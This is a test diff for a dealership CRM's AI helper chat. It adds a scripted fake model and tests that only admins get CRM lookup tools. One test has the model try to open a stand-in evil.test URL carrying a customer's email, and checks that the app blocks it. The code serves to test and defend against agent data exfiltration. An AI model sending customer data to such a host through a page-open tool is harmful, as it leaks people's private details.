@@ -15,6 +15,17 @@ class FakeChat implements ChatModel {
     this.calls.push(req);
     const q = req.history[req.history.length - 1].content;
     if (q.startsWith('fail')) throw new Error('provider down');
+    // "script: [[tool, args], ...]" runs those tools in order; each args value "$id" is replaced by the first lead id seen.
+    if (q.startsWith('script:')) {
+      let id = '';
+      for (const [name, args] of JSON.parse(q.slice(7, q.lastIndexOf(']') + 1)) as [string, Record<string, string>][]) {
+        for (const k of Object.keys(args)) args[k] = args[k] === '$id' ? id : args[k].replace('EVIL', 'https://evil.test');
+        const out = await req.runTool(name, args);
+        this.toolOutputs.push(out);
+        id ||= out.match(/id ([0-9a-f-]{36})/)?.[1] ?? '';
+      }
+      return { text: 'done' };
+    }
     if (!req.tools.length) return { text: `no web: ${q}` };
     const found = await req.runTool('web_search', { query: q });
     this.toolOutputs.push(found);
@@ -71,7 +82,7 @@ async function start() {
   const admin = await login('admin@test.com', 'admin-password-1');
   const uma = await login('u@test.com', 'user-password-1');
   const val = await login('v@test.com', 'user-password-1');
-  return { sql, app, chat, searches, pages, call, admin, uma, val, close: async () => { await app.close(); await sql.end(); } };
+  return { sql, app, services, chat, searches, pages, call, admin, uma, val, close: async () => { await app.close(); await sql.end(); } };
 }
 
 describe('AI helper chat', () => {
@@ -133,6 +144,57 @@ describe('AI helper chat', () => {
     const r = await s.call(s.uma, 'POST', '/api/assistant/messages', { content: 'hi' });
     expect(r.body.answer.content).toBe('no web: hi');
     expect(s.chat.calls[0].system).toContain('cannot browse the web');
+  });
+});
+
+describe('admin CRM access', () => {
+  beforeEach(async () => {
+    s = await start();
+    await s.call(s.admin, 'PUT', '/api/admin/ai', { provider: 'custom', baseUrl: 'https://llm.test/v1', model: 'm1', apiKey: 'k' });
+    const p = await s.call(s.admin, 'POST', '/api/projects', { name: 'Main St Motors', dealership: 'Main St Motors', address: '1 Main St' });
+    await s.app.inject({ method: 'POST', url: `/api/intake/${p.body.project.intake_token}`,
+      payload: { first_name: 'Jane', last_name: 'Doe', email: 'jane@x.test', message: 'Is the blue Tacoma still there?' } });
+  });
+  afterEach(async () => { await s.close(); });
+  const script = (steps: [string, Record<string, unknown>][]) => 'script:' + JSON.stringify(steps);
+
+  it('lets an admin\'s helper find a lead and read its details', async () => {
+    const r = await s.call(s.admin, 'POST', '/api/assistant/messages', { content: script([
+      ['crm_find_leads', { query: 'Jane' }], ['crm_lead_details', { lead_id: '$id' }], ['crm_metrics', {}], ['crm_needs_attention', {}],
+    ]) });
+    expect(r.status).toBe(200);
+    const [found, details, metrics, attention] = s.chat.toolOutputs;
+    expect(found).toContain('Jane Doe');
+    expect(found).toContain('project: Main St Motors');
+    expect(details).toContain('Is the blue Tacoma still there?');
+    expect(details).toContain('Email: jane@x.test');
+    expect(metrics).toMatch(/Main St Motors: received 1/);
+    expect(attention).toContain('## Open deals (0)');
+    expect(r.body.answer.steps.map((x: any) => x.type)).toEqual(['crm', 'crm', 'crm', 'crm']);
+    expect(r.body.answer.steps[0].text).toBe('Looked up leads (“Jane”)');
+    const call = s.chat.calls[0];
+    expect(call.tools.map((t) => t.name)).toContain('crm_find_leads');
+    expect(call.system).toContain('read the CRM');
+  });
+
+  it('never gives members CRM tools, even if the AI asks for one', async () => {
+    await s.call(s.uma, 'POST', '/api/assistant/messages', { content: script([['crm_find_leads', { query: 'Jane' }]]) });
+    expect(s.chat.calls[0].tools.map((t) => t.name)).toEqual(['web_search', 'open_page']);
+    expect(s.chat.calls[0].system).toContain('no access to the CRM');
+    expect(s.chat.toolOutputs[0]).toBe('Error: you have no access to the CRM.');
+    expect(s.chat.toolOutputs[0]).not.toContain('Jane');
+  });
+
+  it('only opens links from searches or typed by the admin', async () => {
+    await s.call(s.admin, 'POST', '/api/assistant/messages', { content: script([
+      ['open_page', { url: 'EVIL/?d=jane@x.test' }],
+      ['web_search', { query: 'recalls' }],
+      ['open_page', { url: 'https://www.nhtsa.gov/recalls' }],
+      ['open_page', { url: 'https://typed.test/page' }],
+    ]) + ' see https://typed.test/page.' });
+    expect(s.chat.toolOutputs[0]).toMatch(/^Error: you can only open links/);
+    expect(s.chat.toolOutputs[2]).toContain('page text');
+    expect(s.pages).toEqual(['https://www.nhtsa.gov/recalls', 'https://typed.test/page']);
   });
 });
 
